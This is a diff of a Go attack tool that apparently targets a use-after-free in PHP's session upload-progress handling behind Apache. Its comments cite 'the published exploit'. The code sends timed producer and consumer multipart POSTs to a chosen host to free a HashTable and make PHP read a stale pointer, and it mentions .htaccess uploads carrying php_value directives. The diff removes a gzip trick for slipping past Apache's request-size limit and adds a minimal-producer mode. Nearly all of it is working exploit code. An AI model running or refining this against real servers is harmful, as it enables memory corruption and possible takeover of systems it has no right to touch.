@@ -9,8 +9,6 @@ package main
 
 import (
 	"bufio"
-	"bytes"
-	"compress/gzip"
 	"crypto/tls"
 	"encoding/binary"
 	"flag"
@@ -30,37 +28,15 @@ type part struct {
 	name     string
 	filename string
 	data     []byte
-	// runLen/runChar express a part as a repeated byte, which avoids
-	// materialising gigabytes for the gzip path.
-	runLen  int
-	runChar byte
-}
-
-// payload returns the part's bytes, materialising a run only when needed.
-func (p part) payload() []byte {
-	if p.data != nil {
-		return p.data
-	}
-	return bytesN(p.runLen, p.runChar)
 }
 
 // writeChunk and writeDelay throttle the request body so the upload stalls.
 var (
 	writeChunk = 1 << 20
 	writeDelay = time.Duration(0)
-	// gzipBody sends the body with Content-Encoding: gzip, which lets the
-	// decompressed field outgrow Apache's 1 GiB LimitRequestBody.
-	gzipBody = false
-	// gzipCons compresses the consumer body too, so the two can be varied apart.
-	gzipCons = false
 	// prodGap is the pause between the producer's response and the consumer
 	// request on the same keep-alive connection.
 	prodGap = 200 * time.Millisecond
-	// hdrN extra request headers of hdrLen bytes each, to match the allocations
-	// the ingress proxy's X-Forwarded-* headers cost the child per request.
-	hdrN    = 0
-	hdrLen  = 8
-	hdrName = "X-Pad"
 )
 
 func buildMultipart(parts []part, boundary string) []byte {
@@ -78,80 +54,13 @@ func buildMultipart(parts []part, boundary string) []byte {
 			out = append(out, "\r\nContent-Type: application/octet-stream"...)
 		}
 		out = append(out, "\r\n\r\n"...)
-		out = append(out, p.payload()...)
+		out = append(out, p.data...)
 		out = append(out, "\r\n"...)
 	}
 	out = append(out, "--"...)
 	out = append(out, boundary...)
 	out = append(out, "--\r\n"...)
 	return out
-}
-
-// buildMultipartGz compresses a multipart body without materialising the
-// huge field: each part's bytes are streamed through the compressor in 1 MiB
-// pieces, so a 32 GiB field costs one buffer.
-func buildMultipartGz(parts []part, boundary string) []byte {
-	var buf bytes.Buffer
-	zw, err := gzip.NewWriterLevel(&buf, gzip.BestSpeed)
-	if err != nil {
-		log.Fatal(err)
-	}
-	var piece [1 << 20]byte
-	head := func(p part) {
-		zw.Write([]byte("--" + boundary + "\r\nContent-Disposition: form-data; name=\"" + p.name + "\""))
-		if p.filename != "" {
-			zw.Write([]byte("; filename=\"" + p.filename + "\"\r\nContent-Type: application/octet-stream"))
-		}
-		zw.Write([]byte("\r\n\r\n"))
-	}
-	for _, p := range parts {
-		head(p)
-		if p.data != nil {
-			zw.Write(p.data)
-		} else {
-			for off := 0; off < p.runLen; off += len(piece) {
-				n := min(len(piece), p.runLen-off)
-				if p.runChar != 'B' {
-					for i := 0; i < n; i++ {
-						piece[i] = p.runChar
-					}
-				}
-				zw.Write(piece[:n])
-			}
-		}
-		zw.Write([]byte("\r\n"))
-	}
-	zw.Write([]byte("--" + boundary + "--\r\n"))
-	if err := zw.Close(); err != nil {
-		log.Fatal(err)
-	}
-	return buf.Bytes()
-}
-
-// buildBody picks the encoded form the caller asked for.
-func buildBody(parts []part, boundary string, gz bool) []byte {
-	if gz {
-		return buildMultipartGz(parts, boundary)
-	}
-	return buildMultipart(parts, boundary)
-}
-
-// gzipAll compresses a body for the Content-Encoding: gzip path. The huge
-// field is one repeated character, so the compressed body is far below
-// Apache's 1 GiB LimitRequestBody while PHP still allocates the full field.
-func gzipAll(b []byte) []byte {
-	var buf bytes.Buffer
-	zw, err := gzip.NewWriterLevel(&buf, gzip.BestSpeed)
-	if err != nil {
-		log.Fatal(err)
-	}
-	if _, err := zw.Write(b); err != nil {
-		log.Fatal(err)
-	}
-	if err := zw.Close(); err != nil {
-		log.Fatal(err)
-	}
-	return buf.Bytes()
 }
 
 // rotateParts is the published tool's worker rotation: 1001 fields of 3000
@@ -192,6 +101,10 @@ var queryExtra, cookieExtra string
 // where PHP looks first. The POST field alone makes the handler take its
 // fallback path, so the two sources can land the id in different chunks.
 var cookieSession string
+
+// plainProd sends a minimal producer: session id, progress name and the big
+// field only, with no filler fields.
+var plainProd bool
 
 func buildQuery(count, size int) string {
 	if count <= 0 {
@@ -244,8 +157,17 @@ func warmupParts() []part {
 }
 
 func producerParts(hugeMB int) []part {
-	parts := make([]part, 0, prodFields+5)
-	for i := 0; i < prodFields; i++ {
+	if plainProd {
+		// A curl-shaped producer: no filler fields, so the freed arData
+		// chunk comes from the smallest possible request post.
+		return []part{
+			{name: sessionName, data: []byte{0}},
+			{name: progressName, data: pvBytes()},
+			part{name: "big", data: bytesN(hugeMB*1024*1024, 'B')},
+		}
+	}
+	parts := make([]part, 0, 1005)
+	for i := 0; i < 1001; i++ {
 		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte("x")})
 	}
 	parts = append(parts,
@@ -262,7 +184,7 @@ func producerParts(hugeMB int) []part {
 		}
 		parts = append(parts, part{name: name, filename: fileName, data: fileBytes()})
 	}
-	parts = append(parts, part{name: "big", runLen: hugeMB * 1024 * 1024, runChar: 'B'})
+	parts = append(parts, part{name: "big", data: bytesN(hugeMB*1024*1024, 'B')})
 	return parts
 }
 
@@ -336,11 +258,6 @@ var fileName = "a.txt"
 // temp files and more multipart buffers alive at the fatal point.
 var fileParts = 1
 
-// prodFields is how many filler fields the producer posts. Crossing
-// max_input_vars makes PHP warn at request startup, which is the
-// INI-diagnostics consumer reading the stale pointer.
-var prodFields = 1001
-
 // fileContent, when set, replaces the filler bytes of the $_FILES part. It is
 // how an .htaccess upload actually carries php_value directives: without it the
 // uploaded file is just 'F' repeated, which Apache reads as inert directives.
@@ -372,20 +289,14 @@ func oneShot(host string, plain bool, path string, body []byte, boundary string)
 	defer conn.Close()
 	_ = conn.SetDeadline(time.Now().Add(2 * reqTimeout))
 	br := bufio.NewReaderSize(conn, 1<<20)
-	_, _, _ = post(conn, br, host, path, body, boundary, "close", gzipBody)
+	_, _, _ = post(conn, br, host, path, body, boundary, "close")
 }
 
-func post(conn net.Conn, br *bufio.Reader, host, path string, body []byte, boundary string, keepalive string, gz bool) (int, []byte, error) {
+func post(conn net.Conn, br *bufio.Reader, host, path string, body []byte, boundary string, keepalive string) (int, []byte, error) {
 	hdr := "POST " + path + queryExtra + " HTTP/1.1\r\n" +
 		"Host: " + host + "\r\n" +
-		"Content-Type: multipart/form-data; boundary=" + boundary + "\r\n"
-	for i := 0; i < hdrN; i++ {
-		hdr += hdrName + strconv.Itoa(i) + ": " + string(bytes.Repeat([]byte{'v'}, hdrLen)) + "\r\n"
-	}
-	if gz {
-		hdr += "Content-Encoding: gzip\r\n"
-	}
-	hdr += "Content-Length: " + strconv.Itoa(len(body)) + "\r\n" +
+		"Content-Type: multipart/form-data; boundary=" + boundary + "\r\n" +
+		"Content-Length: " + strconv.Itoa(len(body)) + "\r\n" +
 		"Connection: " + keepalive + "\r\n"
 	if cookieExtra != "" || cookieSession != "" {
 		var cvals []string
@@ -574,8 +485,6 @@ func main() {
 	keepalive := flag.Bool("keepalive", true, "reuse one connection for the pair")
 	timeout := flag.Duration("timeout", 180*time.Second, "deadline per request")
 	chunk := flag.Int("chunk", 1<<20, "request body write chunk in bytes")
-	gz := flag.Bool("gz", false, "send the producer body with Content-Encoding: gzip")
-	gzcons := flag.Bool("gzcons", false, "also send the consumer body gzip-encoded")
 	delay := flag.Duration("delay", 0, "pause between write chunks, e.g. 300ms")
 	pgap := flag.Duration("pgap", 200*time.Millisecond, "pause between the producer response and the consumer request")
 	predup := flag.Int("predup", 1, "producer passes before the consumer")
@@ -595,20 +504,16 @@ func main() {
 	fsize := flag.Int("fsize", 64, "uploaded file part length in bytes")
 	fname := flag.String("fname", "a.txt", "uploaded file part filename")
 	fparts := flag.Int("fparts", 1, "number of file parts the producer posts")
-	pn := flag.Int("pn", 1001, "producer filler field count; crossing max_input_vars triggers the startup warning")
 	ffile := flag.String("ffile", "", "read the uploaded file part bytes from this local file")
 	gn := flag.Int("gn", 0, "query-string parameter count; allocates $_GET entries")
 	glen := flag.Int("glen", 8, "query-string parameter value length")
 	cn := flag.Int("cn", 0, "extra Cookie header pairs; allocates cookie entries")
 	clen := flag.Int("clen", 8, "extra Cookie header pair value length")
 	ck := flag.String("ck", "", "also present the session id in the Cookie header, with this value")
-	hn := flag.Int("hn", 0, "extra request headers to send, matching the proxy's forwarded headers")
-	hlen := flag.Int("hlen", 8, "value length of each extra request header")
-	hname := flag.String("hname", "X-Pad", "name prefix of the extra request headers")
+	plainProdFlag := flag.Bool("plainprod", false, "send the producer without filler fields")
 	flag.Parse()
-	gzipBody = *gz
-	gzipCons = *gzcons
 	cookieSession = *ck
+	plainProd = *plainProdFlag
 	queryExtra = buildQuery(*gn, *glen)
 	cookieExtra = buildCookies(*cn, *clen)
 	sessionName = *sname
@@ -619,7 +524,6 @@ func main() {
 	fileSize = *fsize
 	fileName = *fname
 	fileParts = max(1, *fparts)
-	prodFields = max(1, *pn)
 	if *ffile != "" {
 		b, err := os.ReadFile(*ffile)
 		if err != nil {
@@ -646,11 +550,6 @@ func main() {
 	}
 	writeDelay = *delay
 	prodGap = *pgap
-	hdrN = *hn
-	hdrLen = *hlen
-	if *hname != "" {
-		hdrName = *hname
-	}
 	if *host == "" {
 		fmt.Fprintln(os.Stderr, "-host required")
 		os.Exit(2)
@@ -672,12 +571,12 @@ func main() {
 		kconn = c
 		kbr = bufio.NewReaderSize(c, 1<<20)
 		if *rotate {
-			_, _, _ = post(kconn, kbr, *host, *path, buildBody(rotateParts(*rotSize), bp, false), bp, "keep-alive", false)
+			_, _, _ = post(kconn, kbr, *host, *path, buildMultipart(rotateParts(*rotSize), bp), bp, "keep-alive")
 			time.Sleep(300 * time.Millisecond)
 		}
 		if *warmup {
 			bw := "BNDRY12345"
-			_, _, _ = post(kconn, kbr, *host, *path, buildBody(warmupParts(), bw, false), bw, "keep-alive", false)
+			_, _, _ = post(kconn, kbr, *host, *path, buildMultipart(warmupParts(), bw), bw, "keep-alive")
 			time.Sleep(500 * time.Millisecond)
 		}
 	}
@@ -690,10 +589,10 @@ func main() {
 			// Each stalled producer pass triggers another php_session_track_init()
 			// free of the HashTable the handler caches pointers into.
 			for k := 0; k < *predup; k++ {
-				pstat, praw, perr = post(kconn, kbr, *host, *path, buildBody(producerParts(*hugeMB), bp, gzipBody), bp, "keep-alive", gzipBody)
+				pstat, praw, perr = post(kconn, kbr, *host, *path, buildMultipart(producerParts(*hugeMB), bp), bp, "keep-alive")
 			}
 			time.Sleep(prodGap)
-			cstat, craw, cerr = post(kconn, kbr, *host, *path, buildBody(consumerParts(*n, *fill), bc, gzipCons), bc, "keep-alive", gzipCons)
+			cstat, craw, cerr = post(kconn, kbr, *host, *path, buildMultipart(consumerParts(*n, *fill), bc), bc, "keep-alive")
 		} else {
 			// The published exploit opens a fresh connection per request, which
 			// lets the pair land on different prefork children.
@@ -713,7 +612,7 @@ func main() {
 			}
 			_ = conn1.SetDeadline(time.Now().Add(2 * *timeout))
 			br1 := bufio.NewReaderSize(conn1, 1<<20)
-			pstat, praw, perr = post(conn1, br1, *host, *path, buildBody(producerParts(*hugeMB), bp, gzipBody), bp, "close", gzipBody)
+			pstat, praw, perr = post(conn1, br1, *host, *path, buildMultipart(producerParts(*hugeMB), bp), bp, "close")
 			_ = conn1.Close()
 			conn2, err := dialHost(*host, *plain)
 			if err != nil {
@@ -722,7 +621,7 @@ func main() {
 			}
 			_ = conn2.SetDeadline(time.Now().Add(2 * *timeout))
 			br2 := bufio.NewReaderSize(conn2, 1<<20)
-			cstat, craw, cerr = post(conn2, br2, *host, *path, buildBody(consumerParts(*n, *fill), bc, gzipCons), bc, "close", gzipCons)
+			cstat, craw, cerr = post(conn2, br2, *host, *path, buildMultipart(consumerParts(*n, *fill), bc), bc, "close")
 			_ = conn2.Close()
 		}
 		ck := cookieValue(craw)
